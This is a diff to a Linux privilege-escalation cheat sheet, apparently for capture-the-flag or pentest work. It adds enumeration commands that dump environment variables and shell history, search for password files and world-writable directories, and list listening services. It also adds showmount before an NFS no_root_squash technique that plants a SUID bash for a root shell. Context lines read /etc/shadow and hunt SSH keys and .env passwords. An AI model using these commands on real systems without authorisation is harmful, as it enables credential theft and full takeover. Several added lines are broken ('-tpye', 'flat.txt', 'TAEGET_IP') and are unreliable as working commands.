@@ -23,6 +23,8 @@ chmod +x /tmp/lse.sh && /tmp/lse.sh -l 2
 ```bash
 # Identity
 id && whoami && hostname
+env
+history 
 cat /etc/os-release && uname -a
 
 # Sudo rights (most important first check)
@@ -41,15 +43,33 @@ crontab -l
 
 # Writable files and directories
 find / -writable -type f 2>/dev/null | grep -v proc
+find / -writable -type d 2>/dev/null
+find / -perm -222 -type d 2>/dev/null
+find / -perm -o w -type d 2>/dev/null
+find / -perm -o x -type d 2>/dev/null
 
 # Network and internal services
+netstat -lt
+netstat -ano
 ss -tlnp && netstat -tulpn 2>/dev/null
 cat /etc/hosts
 
 # Sensitive files
 cat /etc/passwd && cat /etc/shadow 2>/dev/null
+find / -name pass*.txt
 find / -name '*.bak' -o -name '*.old' -o -name 'id_rsa' 2>/dev/null
 find / -name '*.conf' -o -name 'config.php' -o -name '.env' 2>/dev/null | xargs grep -l 'password' 2>/dev/null
+
+find . -name flag.txt
+find /home -name flat.txt
+find / -tpye d -name config
+find / -type f -perm 0777
+find / -perm -a=x
+find /home -user $username
+find / -mtime -10
+find / -atime -10
+find / -cmin -60
+find / -amin -60 
 
 # Processes
 ps aux | grep root
@@ -141,6 +161,9 @@ su hacker
 
 # NFS no_root_squash
 cat /etc/exports                # Look for no_root_squash
+showmount -e TAEGET_IP
+
+mkdir /tmp/nfs
 sudo mount -t nfs TARGET:/share /mnt/nfs
 sudo cp /bin/bash /mnt/nfs/ && sudo chmod +s /mnt/nfs/bash
 # On target: /share/bash -p
